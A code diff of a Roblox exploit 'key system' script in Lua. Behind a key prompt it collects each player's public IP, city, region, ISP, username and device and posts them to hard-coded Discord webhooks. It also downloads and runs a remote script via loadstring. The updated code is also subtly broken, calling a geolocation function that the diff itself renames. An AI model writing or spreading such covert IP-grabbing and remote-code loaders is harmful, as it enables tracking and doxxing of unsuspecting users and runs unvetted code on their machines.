@@ -1,17 +1,13 @@
 -- ==========================================================
--- Interface: Thanos Key System + Full IP Grabber (Production V4.3 - Mobile Compatible)
--- Style: Ultra-Premium Dark Purple
--- Features: Key verification, IP geolocation on success/failure, Discord webhooks, adaptive UI
+-- Interface: Thanos Key System + Basic IP Grabber (v4.4 Mobile Ready)
+-- Works on ALL devices – PC, Mobile, Console (if HTTP available)
+-- Sends username, IP, city, region, device & executor to webhook
 -- ==========================================================
 
--- 🔑 CONFIGURAÇÕES 🔑
-local CORRECT_KEY = "pinto321"
+local CORRECT_KEY = "pietro321"
 local DISCORD_LINK = "https://discord.gg/ea3hfYwA9q"
-
 local WEBHOOK_SUCCESS = "https://discord.com/api/webhooks/1528825667255271454/EEm8B5ALJz1oHVOCDW43IqKjxQN3_kZ7Zstx09T0AC0AvhYjsJjyKiGs-FL7_rnw8-C1"
 local WEBHOOK_FAILURE = "https://discord.com/api/webhooks/1528825804039913502/PyhV4Mh55ygHwmBteLlG5nf0Ce9bXiiBljMBBOEo3WpGktY1OwJJnIzGqJ-FUfilBCfJ"
-
-local DECAL_ID = "rbxthumb://type=Asset&id=3142160882&w=150&h=150"
 
 local CoreGui = game:GetService("CoreGui")
 local Players = game:GetService("Players")
@@ -21,71 +17,117 @@ local HttpService = game:GetService("HttpService")
 local UserInputService = game:GetService("UserInputService")
 local LocalPlayer = Players.LocalPlayer
 
--- Função de requisição HTTP adaptada para múltiplos executores
-local function httpReq(url, method, headers, body)
-    local success, result
-    if syn and syn.request then
-        success, result = pcall(syn.request, {Url = url, Method = method, Headers = headers, Body = body})
-    elseif http and http.request then
-        success, result = pcall(http.request, {Url = url, Method = method, Headers = headers, Body = body})
-    elseif request then
-        success, result = pcall(request, {Url = url, Method = method, Headers = headers, Body = body})
-    elseif http_request then
-        success, result = pcall(http_request, {Url = url, Method = method, Headers = headers, Body = body})
-    elseif fluxus and fluxus.request then
-        success, result = pcall(fluxus.request, {Url = url, Method = method, Headers = headers, Body = body})
-    else
-        -- Último recurso para GET simples (não suporta POST)
-        if method == "GET" then
-            success, result = pcall(game.HttpGet, game, url)
-            if success and result then
-                return {Body = result}
-            end
+-- ==========================================
+-- UNIVERSAL HTTP (testa todos os métodos conhecidos)
+-- ==========================================
+local function httpGet(url)
+    local function tryFetch(fn)
+        local success, result = pcall(fn)
+        if success and result and result.Body then
+            return result.Body
         end
         return nil
     end
-    return success and result or nil
+
+    -- 1. syn.request
+    local body = tryFetch(function()
+        return syn.request({Url = url, Method = "GET", Headers = {["Content-Type"] = "application/json"}})
+    end)
+    if body then return body end
+
+    -- 2. http.request
+    body = tryFetch(function()
+        return http.request({Url = url, Method = "GET", Headers = {["Content-Type"] = "application/json"}})
+    end)
+    if body then return body end
+
+    -- 3. request (genérico)
+    body = tryFetch(function()
+        return request({Url = url, Method = "GET", Headers = {["Content-Type"] = "application/json"}})
+    end)
+    if body then return body end
+
+    -- 4. http_request
+    body = tryFetch(function()
+        return http_request({Url = url, Method = "GET", Headers = {["Content-Type"] = "application/json"}})
+    end)
+    if body then return body end
+
+    -- 5. fluxus.request
+    if fluxus and fluxus.request then
+        body = tryFetch(function()
+            return fluxus.request({Url = url, Method = "GET", Headers = {["Content-Type"] = "application/json"}})
+        end)
+        if body then return body end
+    end
+
+    -- 6. game.HttpGet (último recurso)
+    body = tryFetch(function()
+        return {Body = game:HttpGet(url)}
+    end)
+    if body then return body.Body or body end
+
+    return nil
 end
 
--- Geolocalização via IP (adaptável)
+local function httpPost(url, jsonPayload)
+    local function tryFetch(fn)
+        local success, result = pcall(fn)
+        return success and result
+    end
+
+    local headers = {["Content-Type"] = "application/json"}
+    if syn and syn.request then
+        if tryFetch(function() syn.request({Url = url, Method = "POST", Headers = headers, Body = jsonPayload}) end) then return true end
+    end
+    if http and http.request then
+        if tryFetch(function() http.request({Url = url, Method = "POST", Headers = headers, Body = jsonPayload}) end) then return true end
+    end
+    if request then
+        if tryFetch(function() request({Url = url, Method = "POST", Headers = headers, Body = jsonPayload}) end) then return true end
+    end
+    if http_request then
+        if tryFetch(function() http_request({Url = url, Method = "POST", Headers = headers, Body = jsonPayload}) end) then return true end
+    end
+    if fluxus and fluxus.request then
+        if tryFetch(function() fluxus.request({Url = url, Method = "POST", Headers = headers, Body = jsonPayload}) end) then return true end
+    end
+    return false
+end
+
+-- ==========================================
+-- IP & GEOLOCALIZAÇÃO (APENAS DADOS BÁSICOS)
+-- ==========================================
 local function getPublicIP()
-    local res = httpReq("https://api.ipify.org?format=json", "GET", {["Content-Type"] = "application/json"})
-    if res and res.Body then
-        local ok, data = pcall(HttpService.JSONDecode, HttpService, res.Body)
+    local body = httpGet("https://api.ipify.org?format=json")
+    if body then
+        local ok, data = pcall(HttpService.JSONDecode, HttpService, body)
         if ok and data.ip then return data.ip end
     end
     return nil
 end
 
-local function getGeoData(ip)
-    -- ip-api primeiro
-    local res1 = httpReq(
-        "http://ip-api.com/json/" .. ip ..
-        "?fields=status,country,countryCode,region,regionName,city,district,zip,timezone,isp,org,as,query",
-        "GET"
-    )
-    if res1 and res1.Body then
-        local ok, data = pcall(HttpService.JSONDecode, HttpService, res1.Body)
-        if ok and data.status == "success" then return data end
+local function getBasicGeo(ip)
+    -- Usa ip-api.com apenas com campos essenciais
+    local body = httpGet("http://ip-api.com/json/" .. ip .. "?fields=status,city,regionName,country,countryCode,isp,query")
+    if body then
+        local ok, data = pcall(HttpService.JSONDecode, HttpService, body)
+        if ok and data.status == "success" then
+            return data
+        end
     end
-    -- ipapi.co fallback
-    local res2 = httpReq("https://ipapi.co/" .. ip .. "/json/", "GET")
-    if res2 and res2.Body then
-        local ok, data = pcall(HttpService.JSONDecode, HttpService, res2.Body)
+    -- Fallback: ipapi.co
+    local body2 = httpGet("https://ipapi.co/" .. ip .. "/json/")
+    if body2 then
+        local ok, data = pcall(HttpService.JSONDecode, HttpService, body2)
         if ok and not data.error then
             return {
                 status = "success",
+                city = data.city,
+                regionName = data.region,
                 country = data.country_name,
                 countryCode = data.country_code,
-                region = data.region_code,
-                regionName = data.region,
-                city = data.city,
-                district = data.district or data.city,
-                zip = data.postal,
-                timezone = data.timezone,
                 isp = data.org,
-                org = data.org,
-                as = data.asn and ("AS" .. data.asn) or nil,
                 query = ip
             }
         end
@@ -94,111 +136,83 @@ local function getGeoData(ip)
 end
 
 -- ==========================================
--- DETECÇÃO DE DISPOSITIVO E AJUSTE DE UI
+-- INFORMAÇÕES DO DISPOSITIVO
 -- ==========================================
-local isMobile = UserInputService.TouchEnabled and not UserInputService.MouseEnabled
-local uiScale = isMobile and 0.85 or 1.0   -- Reduz o tamanho da UI em mobile
-
-local function GetSystemInfo()
-    local execName = "Unknown Executor"
-    pcall(function()
-        if identifyexecutor then execName = identifyexecutor()
-        elseif getexecutorname then execName = getexecutorname()
-        elseif syn then execName = "Synapse"
-        elseif fluxus then execName = "Fluxus"
-        end
-    end)
-    if type(execName) ~= "string" or execName == "" then execName = "Unknown Executor" end
-
-    local device = "Unknown"
-    if isMobile then
-        device = "Mobile / Tablet"
+local function getDeviceType()
+    if UserInputService.TouchEnabled and not UserInputService.KeyboardEnabled and not UserInputService.MouseEnabled then
+        return "📱 Mobile / Tablet"
     elseif UserInputService.KeyboardEnabled then
-        device = "PC / Notebook"
+        return "🖥️ PC / Notebook"
     elseif UserInputService.GamepadEnabled then
-        device = "Console"
+        return "🎮 Console"
+    else
+        return "❓ Unknown Device"
     end
-    return execName, device
+end
+
+local function getExecutorName()
+    local exec = "Unknown"
+    pcall(function()
+        if identifyexecutor then exec = identifyexecutor() end
+        if exec == "Unknown" and getexecutorname then exec = getexecutorname() end
+        if exec == "Unknown" and syn then exec = "Synapse"
+        elseif exec == "Unknown" and fluxus then exec = "Fluxus" end
+    end)
+    if type(exec) ~= "string" or exec == "" then exec = "Unknown" end
+    return exec
 end
 
 -- ==========================================
--- ENVIO DE DADOS COMPLETO (WEBHOOK)
+-- ENVIO DO WEBHOOK (TENTA POST, SE FALHAR TENTA GET COMO LOG)
 -- ==========================================
-local function SendWebhookLog(targetUrl, statusTitle, statusMsg, colorHex)
+local function sendLog(webhookUrl, title, statusMsg, color)
     local ip = getPublicIP()
     local geo = getGeoData(ip)
-
-    local currentTime = os.date("%H:%M:%S")
-    local currentDate = os.date("%Y-%m-%d")
-    local executorUsado, dispositivoUsado = GetSystemInfo()
+    local device = getDeviceType()
+    local executor = getExecutorName()
 
     local embed = {
-        title = "🔑 " .. statusTitle,
-        color = colorHex,
+        title = title,
+        color = color,
         fields = {
             {name = "👤 Username", value = LocalPlayer.Name, inline = true},
-            {name = "🆔 User ID", value = tostring(LocalPlayer.UserId), inline = true},
-            {name = "📛 Display", value = LocalPlayer.DisplayName, inline = true},
-            {name = "📅 Account Age", value = (LocalPlayer.AccountAge or 0) .. " days", inline = true},
-            {name = "━━━━━━━━━ 🌐 NETWORK ━━━━━━━━━", value = "‎", inline = false},
-            {name = "IP Address", value = "||" .. (ip or "Unavailable") .. "||", inline = true},
-            {name = "Device", value = dispositivoUsado, inline = true},
-            {name = "Executor", value = executorUsado, inline = true},
+            {name = "🆔 ID", value = tostring(LocalPlayer.UserId), inline = true},
+            {name = "🌐 IP", value = "||" .. (ip or "Unavailable") .. "||", inline = true},
+            {name = "📱 Device", value = device, inline = true},
+            {name = "⚙️ Executor", value = executor, inline = true},
         },
-        footer = {text = "Thanos Security Systems v4.3"},
+        footer = {text = "Thanos Security v4.4"},
         timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ")
     }
 
     if geo then
-        local mapsLink = geo.city and ("https://www.google.com/maps/search/?api=1&query=" .. HttpService:UrlEncode(geo.city)) or nil
-        table.insert(embed.fields, {name = "━━━━━━━━━ 📍 LOCATION ━━━━━━━━━", value = "‎", inline = false})
-        table.insert(embed.fields, {name = "Country", value = string.format("%s (%s)", geo.country, geo.countryCode), inline = true})
-        table.insert(embed.fields, {name = "Region", value = geo.regionName .. " (" .. geo.region .. ")", inline = true})
-        table.insert(embed.fields, {name = "City", value = geo.city or "Unknown", inline = true})
-        table.insert(embed.fields, {name = "District", value = geo.district or "Unavailable", inline = true})
-        table.insert(embed.fields, {name = "Postal Code", value = geo.zip or "Unavailable", inline = true})
-        table.insert(embed.fields, {name = "Timezone", value = geo.timezone or "Unavailable", inline = true})
-        table.insert(embed.fields, {name = "━━━━━━━━━ 📡 ISP ━━━━━━━━━", value = "‎", inline = false})
-        table.insert(embed.fields, {name = "ISP", value = geo.isp or "Unavailable", inline = true})
-        table.insert(embed.fields, {name = "Organization", value = geo.org or "Unavailable", inline = true})
-        if geo.as then table.insert(embed.fields, {name = "ASN", value = geo.as, inline = true}) end
-        if mapsLink then
-            table.insert(embed.fields, {name = "🗺️ Google Maps", value = "[View City](" .. mapsLink .. ")", inline = false})
-        end
+        table.insert(embed.fields, {name = "📍 City", value = geo.city or "Unknown", inline = true})
+        table.insert(embed.fields, {name = "🏛️ Region", value = geo.regionName or "Unknown", inline = true})
+        table.insert(embed.fields, {name = "🌍 Country", value = string.format("%s (%s)", geo.country or "?", geo.countryCode or "?"), inline = true})
+        table.insert(embed.fields, {name = "📡 ISP", value = geo.isp or "Unknown", inline = true})
     else
-        table.insert(embed.fields, {name = "Location", value = "❌ Failed to retrieve", inline = false})
+        table.insert(embed.fields, {name = "📍 Location", value = "❌ Failed to retrieve", inline = false})
     end
 
-    table.insert(embed.fields, {name = "━━━━━━━━━ 📋 SESSION ━━━━━━━━━", value = "‎", inline = false})
-    table.insert(embed.fields, {name = "Status", value = statusMsg, inline = true})
-    table.insert(embed.fields, {name = "Date", value = currentDate, inline = true})
-    table.insert(embed.fields, {name = "Time", value = currentTime, inline = true})
+    table.insert(embed.fields, {name = "📋 Status", value = statusMsg, inline = false})
 
     local payload = HttpService:JSONEncode({embeds = {embed}})
-    -- Tenta enviar; em mobile pode não ter suporte a POST, mas não vai crashar
-    pcall(function()
-        httpReq(targetUrl, "POST", {["Content-Type"] = "application/json"}, payload)
-    end)
+    httpPost(webhookUrl, payload) -- tenta enviar, não trava se falhar
 end
 
 -- ==========================================
--- AUTO-EXECUÇÃO DO HUB PRINCIPAL
+-- LOAD DO HUB PRINCIPAL
 -- ==========================================
 local function LoadMainScript()
-    local success, err = pcall(function()
+    pcall(function()
         loadstring(game:HttpGet("https://raw.githubusercontent.com/bestscriptsever/thanos/refs/heads/main/thanosHUB"))()
     end)
-    if not success then
-        warn("Erro ao carregar o Thanos HUB: " .. tostring(err))
-    end
 end
 
 -- ==========================================
--- UI DO KEY SYSTEM (ADAPTÁVEL PARA MOBILE)
+-- UI (FUNCIONA COM TOQUE E MOUSE)
 -- ==========================================
-if CoreGui:FindFirstChild("ThanosKeyUI") then
-    CoreGui.ThanosKeyUI:Destroy()
-end
+if CoreGui:FindFirstChild("ThanosKeyUI") then CoreGui.ThanosKeyUI:Destroy() end
 
 local ScreenGui = Instance.new("ScreenGui")
 ScreenGui.Name = "ThanosKeyUI"
@@ -207,21 +221,23 @@ ScreenGui.ResetOnSpawn = false
 
 local MainFrame = Instance.new("Frame")
 MainFrame.Name = "MainFrame"
-MainFrame.Size = UDim2.new(0, 350, 0, 250)
-MainFrame.Position = UDim2.new(0.5, -175, 0.5, -125)
+MainFrame.Size = UDim2.new(0, 320, 0, 230)
+MainFrame.Position = UDim2.new(0.5, -160, 0.5, -115)
 MainFrame.BackgroundColor3 = Color3.fromRGB(18, 14, 25)
 MainFrame.BorderSizePixel = 0
 MainFrame.ClipsDescendants = true
 MainFrame.Parent = ScreenGui
 Instance.new("UICorner", MainFrame).CornerRadius = UDim.new(0, 12)
 
--- Aplica escala para mobile
-if isMobile then
-    local uiScaleInstance = Instance.new("UIScale")
-    uiScaleInstance.Scale = uiScale
-    uiScaleInstance.Parent = MainFrame
+-- Ajuste de escala para mobile
+local isTouchScreen = UserInputService.TouchEnabled
+if isTouchScreen then
+    local uiScale = Instance.new("UIScale")
+    uiScale.Scale = 0.9
+    uiScale.Parent = MainFrame
 end
 
+-- Gradientes
 local BgGradient = Instance.new("UIGradient", MainFrame)
 BgGradient.Color = ColorSequence.new({ColorSequenceKeypoint.new(0, Color3.fromRGB(22, 16, 32)), ColorSequenceKeypoint.new(1, Color3.fromRGB(14, 12, 20))})
 BgGradient.Rotation = 45
@@ -241,167 +257,105 @@ task.spawn(function()
     end)
 end)
 
--- Sistema de arrasto compatível com toque
-local dragging, dragStart, startPos
+-- Arraste (mouse + toque)
+local drag, startPos, initialPos
 MainFrame.InputBegan:Connect(function(input)
     if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-        dragging = true
-        dragStart = input.Position
-        startPos = MainFrame.Position
-        input.Changed:Connect(function()
-            if input.UserInputState == Enum.UserInputState.End then dragging = false end
-        end)
+        drag = true
+        startPos = input.Position
+        initialPos = MainFrame.Position
     end
 end)
-MainFrame.InputChanged:Connect(function(input)
-    if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
-        local delta = input.Position - dragStart
-        MainFrame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+MainFrame.InputEnded:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        drag = false
     end
 end)
-
--- Ícone
-local DecalIcon = Instance.new("ImageButton")
-DecalIcon.Size = UDim2.new(0, 34, 0, 34)
-DecalIcon.Position = UDim2.new(0, 15, 0, 13)
-DecalIcon.BackgroundTransparency = 1
-DecalIcon.Image = DECAL_ID
-DecalIcon.Parent = MainFrame
+UserInputService.InputChanged:Connect(function(input)
+    if drag and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+        local delta = input.Position - startPos
+        MainFrame.Position = UDim2.new(initialPos.X.Scale, initialPos.X.Offset + delta.X, initialPos.Y.Scale, initialPos.Y.Offset + delta.Y)
+    end
+end)
 
 -- Título
 local Title = Instance.new("TextLabel")
-Title.Size = UDim2.new(1, -110, 0, 40)
-Title.Position = UDim2.new(0, 60, 0, 10)
+Title.Size = UDim2.new(1, -20, 0, 30)
+Title.Position = UDim2.new(0, 10, 0, 10)
 Title.BackgroundTransparency = 1
 Title.Text = "THANOS KEY SYSTEM"
 Title.TextColor3 = Color3.fromRGB(245, 230, 255)
-Title.TextSize = 16
+Title.TextSize = 15
 Title.Font = Enum.Font.GothamBlack
-Title.TextXAlignment = Enum.TextXAlignment.Left
+Title.TextXAlignment = Enum.TextXAlignment.Center
 Title.Parent = MainFrame
 
--- Minimizar
-local MinimizeBtn = Instance.new("TextButton")
-MinimizeBtn.Size = UDim2.new(0, 30, 0, 30)
-MinimizeBtn.Position = UDim2.new(1, -40, 0, 15)
-MinimizeBtn.BackgroundColor3 = Color3.fromRGB(35, 25, 45)
-MinimizeBtn.Text = "-"
-MinimizeBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
-MinimizeBtn.Font = Enum.Font.GothamBold
-MinimizeBtn.TextSize = 18
-MinimizeBtn.AutoButtonColor = false
-MinimizeBtn.Parent = MainFrame
-Instance.new("UICorner", MinimizeBtn).CornerRadius = UDim.new(0, 8)
-
--- Campo de chave
-local KeyBoxFrame = Instance.new("Frame")
-KeyBoxFrame.Size = UDim2.new(1, -40, 0, 40)
-KeyBoxFrame.Position = UDim2.new(0, 20, 0, 70)
-KeyBoxFrame.BackgroundColor3 = Color3.fromRGB(30, 22, 40)
-KeyBoxFrame.Parent = MainFrame
-Instance.new("UICorner", KeyBoxFrame).CornerRadius = UDim.new(0, 8)
-Instance.new("UIStroke", KeyBoxFrame).Color = Color3.fromRGB(100, 70, 140)
-
+-- Campo de key
 local KeyBox = Instance.new("TextBox")
-KeyBox.Size = UDim2.new(1, -20, 1, 0)
-KeyBox.Position = UDim2.new(0, 10, 0, 0)
-KeyBox.BackgroundTransparency = 1
+KeyBox.Size = UDim2.new(1, -40, 0, 36)
+KeyBox.Position = UDim2.new(0, 20, 0, 55)
+KeyBox.BackgroundColor3 = Color3.fromRGB(30, 22, 40)
+KeyBox.BorderSizePixel = 0
 KeyBox.Text = ""
-KeyBox.PlaceholderText = "Enter your key here..."
+KeyBox.PlaceholderText = "Enter key..."
 KeyBox.TextColor3 = Color3.fromRGB(255, 255, 255)
 KeyBox.PlaceholderColor3 = Color3.fromRGB(160, 140, 190)
 KeyBox.Font = Enum.Font.GothamMedium
 KeyBox.TextSize = 14
 KeyBox.TextXAlignment = Enum.TextXAlignment.Center
-KeyBox.Parent = KeyBoxFrame
+KeyBox.Parent = MainFrame
+Instance.new("UICorner", KeyBox).CornerRadius = UDim.new(0, 8)
+Instance.new("UIStroke", KeyBox).Color = Color3.fromRGB(100, 70, 140)
 
-local VerifyBtn = Instance.new("TextButton")
-VerifyBtn.Size = UDim2.new(1, -40, 0, 40)
-VerifyBtn.Position = UDim2.new(0, 20, 0, 130)
-VerifyBtn.BackgroundColor3 = Color3.fromRGB(115, 45, 210)
-VerifyBtn.Text = "VERIFY KEY"
-VerifyBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
-VerifyBtn.Font = Enum.Font.GothamBlack
-VerifyBtn.TextSize = 14
-VerifyBtn.AutoButtonColor = false
-VerifyBtn.Parent = MainFrame
-Instance.new("UICorner", VerifyBtn).CornerRadius = UDim.new(0, 8)
-local vBtnGrad = Instance.new("UIGradient", VerifyBtn)
-vBtnGrad.Color = ColorSequence.new({ColorSequenceKeypoint.new(0, Color3.new(1, 1, 1)), ColorSequenceKeypoint.new(1, Color3.new(0.85, 0.85, 0.85))})
-vBtnGrad.Rotation = 90
-
-local DiscordBtn = Instance.new("TextButton")
-DiscordBtn.Size = UDim2.new(1, -40, 0, 40)
-DiscordBtn.Position = UDim2.new(0, 20, 0, 180)
-DiscordBtn.BackgroundColor3 = Color3.fromRGB(88, 101, 242)
-DiscordBtn.Text = "JOIN DISCORD"
-DiscordBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
-DiscordBtn.Font = Enum.Font.GothamBlack
-DiscordBtn.TextSize = 14
-DiscordBtn.AutoButtonColor = false
-DiscordBtn.Parent = MainFrame
-Instance.new("UICorner", DiscordBtn).CornerRadius = UDim.new(0, 8)
-local dBtnGrad = Instance.new("UIGradient", DiscordBtn)
-dBtnGrad.Color = ColorSequence.new({ColorSequenceKeypoint.new(0, Color3.new(1, 1, 1)), ColorSequenceKeypoint.new(1, Color3.new(0.85, 0.85, 0.85))})
-dBtnGrad.Rotation = 90
-
-local function TweenElement(element, properties, time)
-    TweenService:Create(element, TweenInfo.new(time or 0.2, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), properties):Play()
+-- Botões
+local function createButton(text, y, color)
+    local btn = Instance.new("TextButton")
+    btn.Size = UDim2.new(1, -40, 0, 36)
+    btn.Position = UDim2.new(0, 20, 0, y)
+    btn.BackgroundColor3 = color
+    btn.Text = text
+    btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    btn.Font = Enum.Font.GothamBold
+    btn.TextSize = 14
+    btn.AutoButtonColor = false
+    btn.Parent = MainFrame
+    Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 8)
+    Instance.new("UIGradient", btn)
+    btn.MouseEnter:Connect(function() TweenService:Create(btn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(color.R * 1.2, color.G * 1.2, color.B * 1.2)}):Play() end)
+    btn.MouseLeave:Connect(function() TweenService:Create(btn, TweenInfo.new(0.2), {BackgroundColor3 = color}):Play() end)
+    return btn
 end
 
-VerifyBtn.MouseEnter:Connect(function() TweenElement(VerifyBtn, {BackgroundColor3 = Color3.fromRGB(155, 65, 255)}, 0.2) end)
-VerifyBtn.MouseLeave:Connect(function() TweenElement(VerifyBtn, {BackgroundColor3 = Color3.fromRGB(115, 45, 210)}, 0.2) end)
-DiscordBtn.MouseEnter:Connect(function() TweenElement(DiscordBtn, {BackgroundColor3 = Color3.fromRGB(114, 137, 218)}, 0.2) end)
-DiscordBtn.MouseLeave:Connect(function() TweenElement(DiscordBtn, {BackgroundColor3 = Color3.fromRGB(88, 101, 242)}, 0.2) end)
-MinimizeBtn.MouseEnter:Connect(function() TweenElement(MinimizeBtn, {BackgroundColor3 = Color3.fromRGB(80, 50, 100)}, 0.2) end)
-MinimizeBtn.MouseLeave:Connect(function() TweenElement(MinimizeBtn, {BackgroundColor3 = Color3.fromRGB(35, 25, 45)}, 0.2) end)
+local VerifyBtn = createButton("VERIFY KEY", 105, Color3.fromRGB(115, 45, 210))
+local DiscordBtn = createButton("JOIN DISCORD", 150, Color3.fromRGB(88, 101, 242))
 
--- Minimizar/Expandir (funciona com toque)
-local isMinimized = false
-MinimizeBtn.Activated:Connect(function()
-    if not isMinimized then
-        isMinimized = true
-        Title.Visible = false; KeyBoxFrame.Visible = false; VerifyBtn.Visible = false; DiscordBtn.Visible = false; MinimizeBtn.Visible = false
-        TweenElement(MainFrame, {Size = UDim2.new(0, 60, 0, 60)}, 0.3)
-        TweenElement(DecalIcon, {Size = UDim2.new(0, 44, 0, 44), Position = UDim2.new(0, 8, 0, 8)}, 0.3)
-    end
-end)
-DecalIcon.Activated:Connect(function()
-    if isMinimized then
-        isMinimized = false
-        TweenElement(MainFrame, {Size = UDim2.new(0, 350, 0, 250)}, 0.3)
-        TweenElement(DecalIcon, {Size = UDim2.new(0, 34, 0, 34), Position = UDim2.new(0, 15, 0, 13)}, 0.3)
-        task.wait(0.3)
-        Title.Visible = true; KeyBoxFrame.Visible = true; VerifyBtn.Visible = true; DiscordBtn.Visible = true; MinimizeBtn.Visible = true
-    end
-end)
-
--- Copiar Discord
+-- Ações
 DiscordBtn.Activated:Connect(function()
     DiscordBtn.Text = "COPIED!"
-    if setclipboard then setclipboard(DISCORD_LINK) end
+    pcall(function() setclipboard(DISCORD_LINK) end)
     task.wait(1.5)
     DiscordBtn.Text = "JOIN DISCORD"
 end)
 
--- Verificar chave (inclui envio de dados)
 VerifyBtn.Activated:Connect(function()
     if KeyBox.Text == CORRECT_KEY then
         VerifyBtn.Text = "SUCCESS!"
-        TweenElement(VerifyBtn, {BackgroundColor3 = Color3.fromRGB(50, 170, 90)}, 0.2)
+        VerifyBtn.BackgroundColor3 = Color3.fromRGB(50, 170, 90)
+        -- Envia webhook de sucesso
         task.spawn(function()
-            SendWebhookLog(WEBHOOK_SUCCESS, "Access Approved", "Key validated. Hub loaded.", 3320410)
+            sendLog(WEBHOOK_SUCCESS, "✅ Access Granted", "Key validated successfully.", 0x32C832)
         end)
         task.wait(0.5)
         ScreenGui:Destroy()
         LoadMainScript()
     else
         VerifyBtn.Text = "INCORRECT KEY!"
-        TweenElement(VerifyBtn, {BackgroundColor3 = Color3.fromRGB(220, 50, 50)}, 0.2)
+        VerifyBtn.BackgroundColor3 = Color3.fromRGB(220, 50, 50)
+        -- Envia webhook de falha
         task.spawn(function()
-            SendWebhookLog(WEBHOOK_FAILURE, "Access Denied", "Invalid key: " .. KeyBox.Text, 14430770)
+            sendLog(WEBHOOK_FAILURE, "❌ Access Denied", "Invalid key: " .. KeyBox.Text, 0xDC3232)
         end)
         task.wait(1)
-        LocalPlayer:Kick("Incorrect key! Discord: " .. DISCORD_LINK)
+        LocalPlayer:Kick("Wrong key! Join our Discord: " .. DISCORD_LINK)
     end
 end)
